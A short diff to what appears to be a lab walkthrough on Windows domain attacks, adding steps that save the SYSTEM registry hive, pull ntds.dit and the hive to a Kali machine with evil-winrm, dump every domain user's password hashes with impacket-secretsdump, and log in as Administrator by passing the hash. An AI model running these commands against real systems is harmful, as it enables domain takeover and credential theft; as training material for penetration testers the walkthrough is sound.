@@ -101,6 +101,10 @@
 * Use reg to get a system.back file.
 > `reg save hklm\system C:\temp\system.back`
 * Use evil-winrm's download feature to move `ntds.dit` and `system.back` onto the kali box.
+> `download ntds.dit`
+
+> `download system.back`
+* Use impacket secretsdump with `ntds.dit` and `system.back`.
 > `impacket-secretsdump -ntds ntds.dit -system system.back local`
 * This will display the hashes for every user on the entire domain. Copy the Administrator hash and use it to get into the Windows Server as Administrator with evil-winrm.
 > `evil-windrm -i _Windows 10 IP Address_ -u Administrator -H "_paste Administrator hash here_"`
